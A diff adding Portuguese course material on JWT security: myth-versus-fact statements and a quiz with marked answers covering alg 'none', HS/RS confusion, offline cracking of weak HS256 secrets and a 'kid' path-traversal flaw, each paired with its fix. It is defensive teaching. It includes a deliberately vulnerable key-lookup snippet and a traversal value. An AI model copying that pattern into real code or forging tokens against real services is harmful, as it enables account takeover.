+    { mito: "Usando uma biblioteca de JWT, estou protegido.", verdade: "Só se você fixar os algoritmos, usar um segredo forte e validar iss, aud e exp. A jose recusa none, mas aceita um segredo fraco e confia na função de chave que você escreve." },
+    { mito: "O ataque de força bruta ao segredo aparece no log e para no rate limit.", verdade: "Ele é offline: com um único token, o atacante testa candidatos no próprio computador. A API só vê o token forjado no final, com assinatura válida." },
+  ]}
+/>
+
+<Quiz
+  id="autenticacao/avancado/ataques-jwt"
+  perguntas={[
+    {
+      enunciado: "Um serviço valida RS256 com uma função que lê o alg do cabeçalho e usa “a chave configurada” do jeito que esse alg pede. A chave configurada é a pública, em PEM, publicada no JWKS. Como um usuário comum forja um token de admin?",
+      alternativas: [
+        { texto: "Não consegue: com a pública não se assina, só se confere.", explicacao: "Vale para RS256. Com alg HS256, a função usa o PEM como segredo de HMAC, e esse “segredo” é público." },
+        { texto: "Assina a carga de admin com alg HS256, usando o PEM público como segredo do HMAC.", correta: true, explicacao: "É a confusão HS/RS. A função calcula o mesmo HMAC com o mesmo PEM e aceita. Algoritmo fixo e chave com tipo certo fecham o ataque." },
+        { texto: "Fatora o módulo RSA de 2048 bits da chave pública para obter a privada e então assinar.", explicacao: "Fatorar RSA de 2048 bits é inviável hoje. O ataque não precisa disso: ele troca o algoritmo." },
+        { texto: "Reaproveita a assinatura de um token de admin antigo.", explicacao: "A assinatura cobre cabeçalho e carga. Colada em outra carga, ela não confere." },
+      ],
+    },
+    {
+      enunciado: "A API usa HS256 e tem rate limit de 5 tentativas por minuto no login. Por que isso não protege contra a quebra do segredo de assinatura?",
+      alternativas: [
+        { texto: "Porque o ataque é offline: com um token, ele testa candidatos sem chamar a API.", correta: true, explicacao: "Cabeçalho, carga e assinatura estão no token. O atacante recalcula o HMAC no próprio computador; a API só vê o token forjado no final." },
+        { texto: "Porque o rate limit conta só por IP, e o atacante distribui as tentativas entre muitos IPs.", explicacao: "Mesmo um limite perfeito não ajudaria: o ataque ao segredo não passa pela API." },
+        { texto: "Porque o HMAC é rápido demais para o rate limit acompanhar.", explicacao: "A velocidade do HMAC importa, mas o motivo é outro: as tentativas nem chegam à API." },
+      ],
+    },
+    {
+      enunciado: "O código passa à jose uma função de chave: (cabecalho) => readFile(`chaves/${cabecalho.kid}`). O que um atacante consegue?",
+      alternativas: [
+        { texto: "Nada, porque a jose confere o kid contra as chaves que conhece.", explicacao: "Quando a chave vem de uma função sua, a jose usa o que a função devolver. Ela não tem lista nenhuma para conferir." },
+        { texto: "Escolher como chave um arquivo de conteúdo conhecido e assinar com ele.", correta: true, explicacao: "Um kid como ../publico/estilo.css aponta para um arquivo que o atacante conhece, e ele assina com esse conteúdo. A correção é procurar o kid numa lista de chaves carregadas." },
+        { texto: "Só ler arquivos do servidor, mas não forjar tokens, porque o algoritmo continua fixo.", explicacao: "O algoritmo fixo não impede o ataque: com HS256 e uma chave escolhida por ele, a assinatura forjada confere." },
+      ],
+    },
+    {
+      enunciado: "Um validador antigo deixa o alg do token decidir a verificação. Qual mudança fecha, de uma vez, o alg none e a confusão HS/RS?",
+      alternativas: [
+        { texto: "Exigir exp e conferir iss e aud em todo token.", explicacao: "São verificações necessárias, mas o atacante escreve exp, iss e aud corretos na carga forjada." },
+        { texto: "Trocar a chave de assinatura por uma nova, mais longa.", explicacao: "Nenhum dos dois ataques depende de descobrir a chave: o none não usa chave, e o HS/RS usa a pública." },
+        { texto: "Servir a API só por HTTPS, para o token não ser alterado no caminho.", explicacao: "Quem forja o token é o próprio cliente, não alguém no meio. O HTTPS não muda o que a API aceita." },
+        { texto: "A API fixar a lista de algoritmos aceitos, sem o none.", correta: true, explicacao: "Com algorithms fixo, o alg do token só é aceito se a API o escolheu. É a seção 3.1 da RFC 8725." },
+      ],
+    },
+  ]}
+/>
